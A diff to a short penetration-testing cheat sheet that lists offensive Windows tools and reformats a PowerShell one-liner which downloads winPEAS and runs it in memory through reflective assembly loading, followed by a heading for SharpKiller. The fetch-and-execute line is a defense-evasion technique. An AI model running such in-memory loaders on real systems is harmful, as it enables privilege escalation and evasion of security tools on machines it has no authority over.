@@ -1,13 +1,12 @@
 Useful Links:
 
-https://github.com/S3cur3Th1sSh1t/PowerSharpPack/tree/master/PowerSharpBinaries
-https://github.com/LuemmelSec/Client-Checker/blob/main/Client-Checker.ps1
-https://raw.githubusercontent.com/itm4n/PrivescCheck/master/PrivescCheck.ps1
+- https://github.com/S3cur3Th1sSh1t/PowerSharpPack/tree/master/PowerSharpBinaries
+- https://github.com/LuemmelSec/Client-Checker/blob/main/Client-Checker.ps1
+- https://raw.githubusercontent.com/itm4n/PrivescCheck/master/PrivescCheck.ps1
 
 Execute Winpeas
 ```
-$url = "https://github.com/carlospolop/PEASS-ng/releases/latest/download/winPEASany_ofs.exe"
-$wp=[System.Reflection.Assembly]::Load([byte[]](Invoke-WebRequest "$url" -UseBasicParsing | Select-Object -ExpandProperty Content)); [winPEAS.Program]::Main("")
+$url = "https://github.com/carlospolop/PEASS-ng/releases/latest/download/winPEASany_ofs.exe";$wp=[System.Reflection.Assembly]::Load([byte[]](Invoke-WebRequest "$url" -UseBasicParsing | Select-Object -ExpandProperty Content)); [winPEAS.Program]::Main("")
 ```
 
 Execute SharpKiller
